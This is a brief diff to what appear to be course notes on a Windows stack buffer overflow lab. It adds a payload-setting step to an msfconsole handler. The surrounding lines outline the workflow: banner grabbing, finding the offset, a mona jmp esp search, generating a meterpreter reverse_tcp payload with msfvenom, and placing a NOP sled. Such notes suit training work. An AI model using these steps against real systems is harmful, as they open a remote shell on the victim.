@@ -34,7 +34,7 @@
 > find the vulnerable server/port, nc banner grab it, create your socket script, find the offset with wiremask.edu, guess and check first  
 > !mona modules, find the vulnerable dll, !mona jmp -r esp -m "essfunc.dll", copy the address  
 > msfvenom -p windows/meterpreter/reverse_tcp lhost=(opstation) lport=4444 -b '\x00\xff\x0A\x0D' -f python  
-> msfconsole, use multi/handler, show options, set lhost 0.0.0.0, run  
+> msfconsole, use multi/handler, show options, set payload windows/meterpreter/reverse_tcp, set lhost 0.0.0.0, run  
 > make sure the NOP sled is right before the shellcode  
 ## afternoon  
 # Day 3  
